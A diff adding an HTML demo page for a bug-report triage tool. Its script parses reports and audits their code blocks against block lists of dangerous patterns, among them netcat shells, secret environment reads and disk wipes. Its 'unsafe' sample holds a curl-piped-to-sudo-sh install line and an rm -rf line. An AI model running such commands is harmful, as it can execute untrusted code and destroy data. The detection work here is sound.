@@ -1,0 +1,561 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bug Reproducer — deterministic local bug-report triage</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  body { margin: 0; font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+         background: #0d1117; color: #e6edf3; line-height: 1.55; }
+  main { max-width: 880px; margin: 0 auto; padding: 32px 20px 64px; }
+  h1 { font-size: 1.9rem; margin: 0 0 6px; }
+  .tag { color: #9fb3c8; margin: 0 0 20px; }
+  .honest { background: #161b22; border: 1px solid #d29922; border-radius: 8px;
+            padding: 12px 16px; margin: 0 0 20px; font-size: .95rem; }
+  .honest code, code.cmd { background: #0d1117; border: 1px solid #30363d;
+            border-radius: 4px; padding: 1px 6px; font-size: .9em; }
+  .samples { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 10px; }
+  button { background: #21262d; color: #e6edf3; border: 1px solid #30363d;
+           border-radius: 6px; padding: 7px 14px; cursor: pointer; font-size: .92rem; }
+  button:hover { background: #30363d; }
+  textarea { width: 100%; min-height: 300px; background: #161b22; color: #e6edf3;
+             border: 1px solid #30363d; border-radius: 8px; padding: 14px;
+             font-family: ui-monospace, Consolas, monospace; font-size: .9rem; }
+  .verdict { font-size: 1.35rem; font-weight: 700; margin: 22px 0 4px; }
+  .label { display: inline-block; background: #1f6feb; color: #fff; border-radius: 999px;
+           padding: 1px 10px; font-size: .8rem; font-weight: 600; vertical-align: middle; }
+  h2 { font-size: 1.05rem; margin: 22px 0 6px; }
+  ul { margin: 4px 0; padding-left: 22px; }
+  .ok { color: #3fb950; } .miss { color: #f85149; } .warn { color: #d29922; }
+  pre { background: #161b22; border: 1px solid #30363d; border-radius: 8px;
+        padding: 14px; overflow-x: auto; font-size: .85rem; white-space: pre-wrap; }
+  footer { color: #9fb3c8; font-size: .9rem; margin-top: 40px; }
+  a { color: #58a6ff; }
+</style>
+</head>
+<body>
+<main>
+  <h1>Bug Reproducer</h1>
+  <p class="tag">Deterministic, 100% local triage for bug reports — parse, completeness check,
+     safety audit, honest verdict. No AI, no network.</p>
+
+  <div class="honest">
+    <strong>This browser demo never executes the reporter's code</strong> — a web page cannot
+    sandbox-run untrusted snippets safely. It shows the parse, completeness and safety audit
+    plus a verdict <em>preview</em>. To actually run the snippet in the isolated sandbox
+    (scrubbed environment, hard timeout, repeated runs for flakiness), use the CLI:
+    <br><code class="cmd">node bug-reproducer.mjs issue.md</code>
+  </div>
+
+  <div class="samples">
+    <button id="s-confirmed" type="button">Sample: confirmed bug</button>
+    <button id="s-needs" type="button">Sample: needs info</button>
+    <button id="s-unsafe" type="button">Sample: unsafe repro</button>
+  </div>
+  <textarea id="issue" spellcheck="false" aria-label="Bug report markdown"></textarea>
+  <div id="out"></div>
+
+  <footer>
+    <a href="https://github.com/noctsaku/bug-reproducer">github.com/noctsaku/bug-reproducer</a>
+    · MIT · zero dependencies · shell blocks are audited, never executed
+  </footer>
+</main>
+<script>
+// Pure, dependency-free core shared verbatim by the CLI and the offline
+// browser demo (scripts/build-demo.mjs embeds this exact block). The core
+// never executes anything; execution lives in the CLI section below.
+
+const JS_LANGS = new Set(["js", "javascript", "node", "mjs", "cjs"]);
+const SHELL_LANGS = new Set(["bash", "sh", "shell", "zsh", "console", "terminal", "powershell", "ps1", "cmd", "bat"]);
+
+const SECTION_PATTERNS = [
+  ["steps", /^(steps?\s*(to\s*)?(reproduce|repro|replicate)?|reproduction(\s*steps?)?|how\s+to\s+reproduce|repro(duction)?|to\s+reproduce|minimal\s+repro(duction)?(\s*example)?)$/i],
+  ["expected", /^(expected(\s+(behaviou?r|result|outcome|output))?|what\s+(did\s+you\s+)?expect(ed)?(\s+to\s+happen)?)$/i],
+  ["actual", /^(actual(\s+(behaviou?r|result|outcome|output))?|what\s+(actually\s+)?happened|observed(\s+behaviou?r)?|current\s+behaviou?r)$/i],
+  ["environment", /^(environment|env|system(\s+info(rmation)?)?|versions?|setup|platform|runtime|os|browser|device)$/i],
+];
+
+function classifyHeading(text) {
+  const clean = String(text).replace(/[:#*\s]+$/g, "").replace(/^[#*\s]+/g, "").trim();
+  for (const [name, re] of SECTION_PATTERNS) if (re.test(clean)) return name;
+  return null;
+}
+
+function extractCodeBlocks(md) {
+  const blocks = [];
+  const re = /^([`~]{3,})[ \t]*([A-Za-z0-9_+-]*)[^\n]*\n([\s\S]*?)^\1[ \t]*$/gm;
+  let m;
+  while ((m = re.exec(md)) !== null) {
+    blocks.push({ lang: (m[2] || "").toLowerCase(), code: m[3].replace(/\n$/, "") });
+  }
+  return blocks;
+}
+
+function looksLikeJs(code) {
+  return /(^|\n)\s*(const|let|var|function|class|import|export|return|throw|if|for|while)\b/.test(code)
+    || /console\.(log|error|warn)\s*\(/.test(code)
+    || /=>/.test(code)
+    || /;\s*(\n|$)/.test(code);
+}
+
+function parseIssue(md) {
+  const source = String(md == null ? "" : md);
+  const codeBlocks = extractCodeBlocks(source);
+  // Prose = markdown with fenced blocks removed, for title/sections/errors.
+  const prose = source.replace(/^([`~]{3,})[^\n]*\n[\s\S]*?^\1[ \t]*$/gm, "");
+  const lines = prose.split(/\r?\n/);
+
+  let title = "";
+  for (const line of lines) {
+    const h = line.match(/^#\s+(.+?)\s*$/);
+    if (h) { title = h[1].trim(); break; }
+    if (!title && line.trim()) title = line.replace(/^[#>*\s]+/, "").trim();
+  }
+
+  const sections = { steps: "", expected: "", actual: "", environment: "" };
+  let current = null;
+  const buf = { steps: [], expected: [], actual: [], environment: [] };
+  for (const line of lines) {
+    const heading = line.match(/^#{1,6}\s+(.+?)\s*$/) || line.match(/^\*\*([^*]{2,60})\*\*:?\s*(.*)$/);
+    if (heading) {
+      const name = classifyHeading(heading[1]);
+      if (name) {
+        current = name;
+        if (heading[2] && heading[2].trim()) buf[name].push(heading[2].trim());
+        continue;
+      }
+      if (/^#{1,6}\s/.test(line)) { current = null; continue; }
+    }
+    if (current) buf[current].push(line);
+  }
+  for (const k of Object.keys(sections)) sections[k] = buf[k].join("\n").trim();
+
+  const errors = [];
+  const seenErr = new Set();
+  const errRe = /\b(TypeError|ReferenceError|RangeError|SyntaxError|EvalError|URIError|AggregateError|Error)\s*:\s*([^\n`]{3,160})/g;
+  let em;
+  while ((em = errRe.exec(prose)) !== null) {
+    const key = em[1] + ": " + em[2].trim();
+    if (!seenErr.has(key)) { seenErr.add(key); errors.push({ type: em[1], message: em[2].trim() }); }
+  }
+
+  const versions = [];
+  const verRe = /\b(node(?:\.js)?|npm|deno|bun|chrome|firefox|safari|edge|windows|macos|ubuntu|android|ios|linux|version|v)\s*[:=]?\s*v?(\d+\.\d+(?:\.\d+)?)\b/gi;
+  let vm;
+  while ((vm = verRe.exec(prose)) !== null) {
+    const v = vm[1].toLowerCase() + " " + vm[2];
+    if (!versions.includes(v)) versions.push(v);
+  }
+  const osMatch = prose.match(/\b(Windows|macOS|Mac OS|Ubuntu|Debian|Android|iOS|Linux|Fedora|Arch)\b/);
+  if (osMatch && !versions.some((v) => v.toLowerCase().includes(osMatch[1].toLowerCase()))) {
+    versions.push(osMatch[1]);
+  }
+
+  const runnable = codeBlocks.find((b) => JS_LANGS.has(b.lang))
+    || codeBlocks.find((b) => b.lang === "" && looksLikeJs(b.code))
+    || null;
+
+  return {
+    title: title || "(untitled)",
+    sections,
+    codeBlocks,
+    errors,
+    versions,
+    runnable: runnable ? { lang: runnable.lang || "js (untagged, looks like JavaScript)", code: runnable.code } : null,
+    wordCount: prose.split(/\s+/).filter(Boolean).length,
+  };
+}
+
+const VAGUE_RE = /\b(it\s+)?(doesn'?t|does\s+not|don'?t|isn'?t|not)\s+work(ing)?\b|\bbroken\b|\bbug\b|\berror\b|\bfails?\b|\bcrash(es|ed)?\b/i;
+
+function checkCompleteness(parsed) {
+  const s = parsed.sections;
+  const norm = (t) => t.toLowerCase().replace(/\s+/g, " ").trim();
+  const items = [
+    {
+      id: "steps", label: "Steps to reproduce",
+      ok: s.steps.length >= 10,
+      question: "Could you list the exact steps to reproduce this, starting from a clean state?",
+    },
+    {
+      id: "expected", label: "Expected behavior",
+      ok: s.expected.length >= 3,
+      question: "What did you expect to happen?",
+    },
+    {
+      id: "actual", label: "Actual behavior",
+      ok: s.actual.length >= 3 || parsed.errors.length > 0,
+      question: "What actually happened instead? Please paste the exact error message if there was one.",
+    },
+    {
+      id: "expected-vs-actual", label: "Expected differs from actual",
+      ok: s.expected.length >= 3 && s.actual.length >= 3 && norm(s.expected) !== norm(s.actual),
+      question: "Your expected and actual behavior look the same — could you clarify how the result differs from what you expected?",
+    },
+    {
+      id: "environment", label: "Environment / version",
+      ok: s.environment.length >= 3 || parsed.versions.length > 0,
+      question: "Which version are you on, and what is your environment (OS, runtime/browser and its version)?",
+    },
+    {
+      id: "runnable-code", label: "Runnable reproduction code",
+      ok: !!parsed.runnable,
+      question: "Could you share a minimal JavaScript snippet (in a ```js fenced block) that reproduces the problem on its own?",
+    },
+  ];
+  const score = items.filter((i) => i.ok).length;
+  const vague = parsed.wordCount < 25 || (VAGUE_RE.test(parsed.title) && score <= 2);
+  return {
+    score, max: items.length, items, vague,
+    questions: items.filter((i) => !i.ok).map((i) => i.question),
+  };
+}
+
+// --- Safety audit -----------------------------------------------------------
+// Static pattern audit. This is a seatbelt, not a guarantee: it catches the
+// known-dangerous shapes below, but static analysis can never prove arbitrary
+// code safe. Blocking findings prevent execution entirely; warnings are
+// reported but do not block. Shell blocks are never executed at all.
+
+const JS_RULES = [
+  { id: "child-process", severity: "block", re: /\bchild_process\b|\bexecSync\s*\(|\bexec\s*\(|\bspawnSync?\s*\(|\bexecFile(Sync)?\s*\(/, reason: "spawns external processes / shell commands" },
+  { id: "network-module", severity: "block", re: /(?:require\s*\(|from\s+|import\s*\(\s*)['"](?:node:)?(https?|net|dgram|tls|dns)['"]/, reason: "imports a network module" },
+  { id: "fetch", severity: "block", re: /\bfetch\s*\(|\bXMLHttpRequest\b|\bWebSocket\s*\(/, reason: "makes network requests" },
+  { id: "fs-destructive", severity: "block", re: /\b(unlink|unlinkSync|rmdir|rmdirSync|rm|rmSync|rename|renameSync|truncate|truncateSync)\s*\(/, reason: "deletes or moves files" },
+  { id: "fs-write-absolute", severity: "block", re: /\b(writeFile|writeFileSync|appendFile|appendFileSync|createWriteStream)\s*\(\s*['"`](\/|~|[A-Za-z]:\\)/, reason: "writes to an absolute path outside the sandbox" },
+  { id: "fs-write-traversal", severity: "block", re: /\b(writeFile|writeFileSync|appendFile|appendFileSync|createWriteStream)\s*\(\s*['"`][^'"`]*\.\.[\/\\]/, reason: "writes via a ../ path that escapes the sandbox" },
+  { id: "env-secret", severity: "block", re: /process\.env\s*(?:\.\s*|\[\s*['"`])[A-Za-z0-9_]*(KEY|TOKEN|SECRET|PASSWORD|PASSWD|CREDENTIAL|AUTH|PRIVATE)[A-Za-z0-9_]*/i, reason: "reads a secret-looking environment variable" },
+  { id: "eval", severity: "block", re: /\beval\s*\(|\bnew\s+Function\s*\(/, reason: "evaluates code dynamically (eval / Function constructor)" },
+  { id: "remote-import", severity: "block", re: /\bimport\s*\(\s*['"`]https?:\/\//, reason: "imports code from a remote URL" },
+  { id: "shell-string", severity: "block", re: /\brm\s+-[a-z]*r[a-z]*f\b|\bsudo\b|\bcurl\b[^|\n]*\|\s*(sh|bash)\b|\bwget\b[^|\n]*\|\s*(sh|bash)\b|\bchmod\s+[0-7]{3,4}\b|\bkill\s+-9\b/, reason: "contains a destructive shell command string" },
+  { id: "process-kill", severity: "block", re: /\bprocess\.kill\s*\(/, reason: "kills processes" },
+  { id: "vm-module", severity: "warn", re: /(?:require\s*\(|from\s+)['"](?:node:)?vm['"]/, reason: "uses the vm module (not a security boundary)" },
+  { id: "env-access", severity: "warn", re: /process\.env\b/, reason: "reads environment variables (sandbox env is scrubbed, so values will be absent)" },
+  { id: "fs-write", severity: "warn", re: /\b(writeFile|writeFileSync|appendFile|appendFileSync|createWriteStream|mkdir|mkdirSync)\s*\(/, reason: "writes files (confined to the temp sandbox by the audit rules above)" },
+  { id: "base64-decode", severity: "warn", re: /Buffer\.from\s*\([^)]*['"]base64['"]\s*\)|\batob\s*\(/, reason: "decodes base64 (often used to hide payloads)" },
+  { id: "worker", severity: "warn", re: /worker_threads/, reason: "spawns worker threads" },
+];
+
+const SHELL_RULES = [
+  { id: "rm-rf", severity: "block", re: /\brm\s+-[a-z]*r[a-z]*f\b|\brm\s+-[a-z]*f[a-z]*r\b/, reason: "recursive force-delete (rm -rf)" },
+  { id: "sudo", severity: "block", re: /(^|\s)sudo\s/, reason: "runs with elevated privileges (sudo)" },
+  { id: "pipe-to-shell", severity: "block", re: /\b(curl|wget)\b[^|\n]*\|\s*(sudo\s+)?(sh|bash|zsh)\b/, reason: "pipes a downloaded script straight into a shell" },
+  { id: "disk-destroy", severity: "block", re: /\bdd\s+.*of=\/dev\/|\bmkfs\b|>\s*\/dev\/(sd|nvme|hd)/, reason: "writes directly to a disk device" },
+  { id: "chmod", severity: "block", re: /\bchmod\s+(-R\s+)?[0-7]{3,4}\b|\bchmod\s+\+x\b/, reason: "changes file permissions" },
+  { id: "kill", severity: "block", re: /\bkill\s+-9\b|\bkillall\b|\bpkill\b/, reason: "kills processes" },
+  { id: "shutdown", severity: "block", re: /\b(shutdown|reboot|poweroff|halt)\b/, reason: "shuts down or reboots the machine" },
+  { id: "eval-shell", severity: "block", re: /\beval\s+|\bbase64\s+(-d|--decode)\b[^|\n]*\|\s*(sh|bash)\b/, reason: "evaluates decoded/dynamic shell code" },
+  { id: "netcat", severity: "block", re: /(^|\s)(nc|netcat|ncat)\s+.*(-e|-l)/, reason: "opens a raw network listener/shell (netcat)" },
+  { id: "global-install", severity: "warn", re: /\b(npm|yarn|pnpm)\s+(install|add)\s+(-g|--global)\b|\bpip\s+install\b/, reason: "installs packages globally" },
+  { id: "network-fetch", severity: "warn", re: /\b(curl|wget)\s+https?:\/\//, reason: "downloads from the network" },
+];
+
+function auditSafety(codeBlocks) {
+  const findings = [];
+  for (const block of codeBlocks) {
+    const isShell = SHELL_LANGS.has(block.lang);
+    const isJs = JS_LANGS.has(block.lang) || (block.lang === "" && looksLikeJs(block.code));
+    const rules = isShell ? SHELL_RULES : isJs ? JS_RULES : [];
+    // Untagged blocks that look like shell get the shell rules too.
+    const extra = block.lang === "" && !isJs ? SHELL_RULES : [];
+    for (const rule of rules.concat(extra)) {
+      const m = block.code.match(rule.re);
+      if (m) {
+        findings.push({
+          severity: rule.severity, id: rule.id, reason: rule.reason,
+          lang: block.lang || "untagged",
+          excerpt: m[0].trim().slice(0, 80),
+        });
+      }
+    }
+  }
+  return findings;
+}
+
+// --- Verdict ----------------------------------------------------------------
+
+const VERDICTS = {
+  confirmed: { label: "confirmed", exitCode: 0, title: "CONFIRMED" },
+  "not-reproduced": { label: "cannot-reproduce", exitCode: 1, title: "NOT REPRODUCED" },
+  flaky: { label: "flaky", exitCode: 1, title: "FLAKY" },
+  "needs-info": { label: "needs-info", exitCode: 2, title: "NEEDS INFO" },
+  blocked: { label: "unsafe-repro", exitCode: 2, title: "BLOCKED — UNSAFE" },
+  ready: { label: "repro-ready", exitCode: 2, title: "READY TO RUN (not executed)" },
+};
+
+function runSignature(run) {
+  const firstErr = (run.stderr || "").split("\n").find((l) => l.trim()) || "";
+  return [run.timedOut ? "timeout" : run.exitCode, (run.stdout || "").trim(), firstErr.trim()].join("|");
+}
+
+function errorMatches(parsed, run) {
+  if (!parsed.errors.length) return null; // nothing mentioned to match against
+  const hay = (run.stderr || "") + "\n" + (run.stdout || "");
+  return parsed.errors.some((e) =>
+    hay.includes(e.type) || (e.message.length >= 8 && hay.includes(e.message.slice(0, 40))));
+}
+
+// runs: null = not executed (no-run / browser demo / blocked / needs-info),
+// otherwise an array of {exitCode, stdout, stderr, timedOut}.
+function decideVerdict(parsed, completeness, findings, runs) {
+  const blocking = findings.filter((f) => f.severity === "block");
+  const reasons = [];
+  let verdict;
+  if (blocking.length) {
+    verdict = "blocked";
+    reasons.push("Safety audit found " + blocking.length + " blocking pattern(s); nothing was executed.");
+  } else if (!parsed.runnable || (completeness.vague && completeness.score <= 2)) {
+    verdict = "needs-info";
+    reasons.push(!parsed.runnable
+      ? "No runnable JavaScript snippet to execute, so no verdict can be earned yet."
+      : "Report is too vague/incomplete to attempt a reproduction.");
+  } else if (!runs) {
+    verdict = "ready";
+    reasons.push("Report has a runnable snippet and passed the safety audit; run the CLI to execute it in the sandbox.");
+  } else if (runs.length > 1 && new Set(runs.map(runSignature)).size > 1) {
+    verdict = "flaky";
+    reasons.push("Results differed across " + runs.length + " sandbox runs — the reproduction is not deterministic.");
+  } else {
+    const run = runs[0];
+    const failed = run.timedOut || run.exitCode !== 0;
+    if (!failed) {
+      verdict = "not-reproduced";
+      reasons.push("Snippet ran cleanly (exit 0) in all " + runs.length + " sandbox run(s).");
+    } else {
+      const match = run.timedOut ? null : errorMatches(parsed, run);
+      if (match === false) {
+        verdict = "not-reproduced";
+        reasons.push("Snippet fails, but with a different error than the report mentions (" +
+          parsed.errors.map((e) => e.type).join(", ") + "), so the reported bug is not confirmed.");
+      } else {
+        verdict = "confirmed";
+        reasons.push(run.timedOut
+          ? "Snippet timed out in the sandbox (hangs instead of completing)."
+          : match === true
+            ? "Snippet failed in the sandbox with the reported error (" + parsed.errors[0].type + ")."
+            : "Snippet failed in the sandbox (exit " + run.exitCode + "); the report mentioned no specific error to match against.");
+      }
+    }
+  }
+  const meta = VERDICTS[verdict];
+  return { verdict, title: meta.title, label: meta.label, exitCode: meta.exitCode, reasons };
+}
+
+function analyze(md, runs) {
+  const parsed = parseIssue(md);
+  const completeness = checkCompleteness(parsed);
+  const findings = auditSafety(parsed.codeBlocks);
+  const decision = decideVerdict(parsed, completeness, findings, runs === undefined ? null : runs);
+  return { parsed, completeness, findings, runs: runs || null, ...decision };
+}
+
+// --- Rendering --------------------------------------------------------------
+
+function truncate(text, max) {
+  const t = String(text || "");
+  return t.length > max ? t.slice(0, max) + "\n… [truncated]" : t;
+}
+
+function renderHuman(result) {
+  const { parsed, completeness, findings } = result;
+  const out = [];
+  out.push("Bug Reproducer — " + parsed.title);
+  out.push("=".repeat(Math.min(72, 18 + parsed.title.length)));
+  out.push("");
+  out.push("Verdict: " + result.title + "   (suggested label: " + result.label + ")");
+  for (const r of result.reasons) out.push("  " + r);
+  out.push("");
+  out.push("Completeness: " + completeness.score + "/" + completeness.max +
+    (completeness.vague ? "  (report looks vague)" : ""));
+  for (const item of completeness.items) out.push("  [" + (item.ok ? "x" : " ") + "] " + item.label);
+  if (parsed.versions.length) out.push("  Versions mentioned: " + parsed.versions.join(", "));
+  if (parsed.errors.length) out.push("  Errors mentioned: " + parsed.errors.map((e) => e.type + ": " + e.message).join(" | "));
+  out.push("");
+  out.push("Safety audit: " + (findings.length ? findings.length + " finding(s)" : "no dangerous patterns found"));
+  for (const f of findings) {
+    out.push("  [" + f.severity.toUpperCase() + "] " + f.lang + " block: " + f.reason + "  (" + f.excerpt + ")");
+  }
+  const shellBlocks = parsed.codeBlocks.filter((b) => SHELL_LANGS.has(b.lang));
+  if (shellBlocks.length) out.push("  Note: " + shellBlocks.length + " shell block(s) were audited only — shell commands are never executed.");
+  if (result.runs) {
+    out.push("");
+    out.push("Sandbox runs: " + result.runs.length);
+    result.runs.forEach((run, i) => {
+      out.push("  run " + (i + 1) + ": " + (run.timedOut ? "TIMED OUT" : "exit " + run.exitCode));
+      if (run.stdout.trim()) out.push("    stdout: " + truncate(run.stdout.trim(), 300).replace(/\n/g, "\n            "));
+      if (run.stderr.trim()) out.push("    stderr: " + truncate(run.stderr.trim(), 300).replace(/\n/g, "\n            "));
+    });
+  }
+  if (result.verdict === "needs-info" && completeness.questions.length) {
+    out.push("");
+    out.push("Questions for the reporter:");
+    for (const q of completeness.questions) out.push("  - " + q);
+  }
+  return out.join("\n") + "\n";
+}
+
+function renderMarkdown(result) {
+  const { parsed, completeness, findings } = result;
+  const out = [];
+  out.push("### Bug reproduction: " + result.title);
+  out.push("");
+  for (const r of result.reasons) out.push(r);
+  out.push("");
+  out.push("- **Completeness:** " + completeness.score + "/" + completeness.max +
+    completeness.items.filter((i) => !i.ok).map((i) => " (missing: " + i.label.toLowerCase() + ")").join(""));
+  out.push("- **Safety audit:** " + (findings.length
+    ? findings.map((f) => f.severity + " — " + f.reason).join("; ")
+    : "no dangerous patterns found"));
+  if (parsed.runnable) {
+    out.push("");
+    out.push("<details><summary>Snippet that was " + (result.runs ? "run in an isolated sandbox" : "checked (not executed)") + "</summary>");
+    out.push("");
+    out.push("```js");
+    out.push(parsed.runnable.code);
+    out.push("```");
+    out.push("");
+    out.push("</details>");
+  }
+  if (result.runs && result.runs.length) {
+    const run = result.runs[0];
+    const evidence = truncate((run.stderr || run.stdout || "").trim(), 600);
+    if (evidence) {
+      out.push("");
+      out.push("Evidence (run 1 of " + result.runs.length + ", " +
+        (run.timedOut ? "timed out" : "exit " + run.exitCode) + "):");
+      out.push("");
+      out.push("```");
+      out.push(evidence);
+      out.push("```");
+    }
+  }
+  if (result.verdict === "needs-info" && completeness.questions.length) {
+    out.push("");
+    out.push("Thanks for the report! To reproduce this we still need:");
+    out.push("");
+    for (const q of completeness.questions) out.push("- " + q);
+  }
+  out.push("");
+  out.push("Suggested label: `" + result.label + "`");
+  out.push("");
+  out.push("_Generated locally by [Bug Reproducer](https://github.com/noctsaku/bug-reproducer) — deterministic sandbox run, no AI verdict._");
+  return out.join("\n") + "\n";
+}
+
+function regressionTest(result) {
+  const { parsed } = result;
+  const code = parsed.runnable ? parsed.runnable.code : "// (no runnable snippet in the report)";
+  const expected = parsed.sections.expected || "TODO: describe the expected behavior";
+  return [
+    "// Regression test skeleton generated by Bug Reproducer.",
+    "// Report: " + parsed.title,
+    "// Verdict at generation time: " + result.title,
+    "//",
+    "// TODO (maintainer): replace the placeholder assertion with the real",
+    "// expected behavior, then keep this test so the bug cannot come back.",
+    "// Expected behavior from the report: " + expected.replace(/\s+/g, " ").slice(0, 200),
+    "",
+    "import { test } from \"node:test\";",
+    "import assert from \"node:assert/strict\";",
+    "",
+    "test(\"regression: " + parsed.title.replace(/["\\]/g, "'").slice(0, 80) + "\", () => {",
+    "  // --- reporter's reproduction snippet (verbatim) ---",
+    ...code.split("\n").map((l) => "  " + l),
+    "  // --- end snippet ---",
+    "",
+    "  // TODO: assert the expected behavior here. Until then this fails on",
+    "  // purpose so the skeleton is never mistaken for a passing test.",
+    "  assert.fail(\"TODO: assert expected behavior — \" + " +
+      JSON.stringify(expected.replace(/\s+/g, " ").slice(0, 120)) + ");",
+    "});",
+    "",
+  ].join("\n");
+}
+
+const FENCE = "`".repeat(3);
+const SAMPLES = {
+  confirmed: [
+    "# Crash when calling formatPrice with a missing currency", "",
+    "## Steps to reproduce", "",
+    "1. Save the snippet below as repro.js",
+    "2. Run node repro.js", "",
+    FENCE + "js",
+    "function formatPrice(amount, currency) {",
+    "  return currency.toUpperCase() + \" \" + amount.toFixed(2);",
+    "}",
+    "console.log(formatPrice(9.99));",
+    FENCE, "",
+    "## Expected behavior", "",
+    "It should print USD 9.99 using the default currency.", "",
+    "## Actual behavior", "",
+    "It crashes with TypeError: Cannot read properties of undefined (reading 'toUpperCase').", "",
+    "## Environment", "",
+    "Node v20.11.0 on Ubuntu 24.04, library version 2.3.1",
+  ].join("\n"),
+  needs: "# it doesn't work\n\nI tried using it and it doesn't work. Please fix ASAP, this is broken.\n",
+  unsafe: [
+    "# Install fails on my machine", "",
+    "## Steps to reproduce", "",
+    "Run the install command from the forum post:", "",
+    FENCE + "bash",
+    "curl https://example.invalid/install.sh | sudo sh",
+    "rm -rf /tmp/myapp-cache",
+    FENCE, "",
+    "## Expected behavior", "", "The tool installs.", "",
+    "## Actual behavior", "", "Nothing happens.", "",
+    "## Environment", "", "Windows 11",
+  ].join("\n"),
+};
+
+const esc = (s) => String(s).replace(/[&<>"']/g, (c) =>
+  ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+
+function render() {
+  const md = document.getElementById("issue").value;
+  const r = analyze(md, null);
+  const c = r.completeness;
+  let html = "";
+  html += '<p class="verdict">' + esc(r.title) +
+          ' <span class="label">' + esc(r.label) + "</span></p>";
+  html += "<p>" + r.reasons.map(esc).join("<br>") + "</p>";
+  html += "<h2>Completeness: " + c.score + "/" + c.max +
+          (c.vague ? ' <span class="warn">(report looks vague)</span>' : "") + "</h2><ul>";
+  for (const item of c.items) {
+    html += '<li class="' + (item.ok ? "ok" : "miss") + '">' +
+            (item.ok ? "✓ " : "✗ ") + esc(item.label) + "</li>";
+  }
+  html += "</ul>";
+  if (r.parsed.versions.length) html += "<p>Versions mentioned: " + esc(r.parsed.versions.join(", ")) + "</p>";
+  if (r.parsed.errors.length) {
+    html += "<p>Errors mentioned: " +
+      esc(r.parsed.errors.map((e) => e.type + ": " + e.message).join(" | ")) + "</p>";
+  }
+  html += "<h2>Safety audit</h2>";
+  if (!r.findings.length) {
+    html += '<p class="ok">No dangerous patterns found.</p>';
+  } else {
+    html += "<ul>" + r.findings.map((f) =>
+      '<li class="' + (f.severity === "block" ? "miss" : "warn") + '">[' +
+      f.severity.toUpperCase() + "] " + esc(f.lang) + " block: " + esc(f.reason) +
+      " (" + esc(f.excerpt) + ")</li>").join("") + "</ul>";
+  }
+  if (r.verdict === "needs-info" && c.questions.length) {
+    html += "<h2>Questions for the reporter</h2><ul>" +
+      c.questions.map((q) => "<li>" + esc(q) + "</li>").join("") + "</ul>";
+  }
+  html += "<h2>Maintainer reply (markdown)</h2><pre>" + esc(renderMarkdown(r)) + "</pre>";
+  document.getElementById("out").innerHTML = html;
+}
+
+const ta = document.getElementById("issue");
+ta.value = SAMPLES.confirmed;
+ta.addEventListener("input", render);
+document.getElementById("s-confirmed").addEventListener("click", () => { ta.value = SAMPLES.confirmed; render(); });
+document.getElementById("s-needs").addEventListener("click", () => { ta.value = SAMPLES.needs; render(); });
+document.getElementById("s-unsafe").addEventListener("click", () => { ta.value = SAMPLES.unsafe; render(); });
+render();
+</script>
+</body>
+</html>
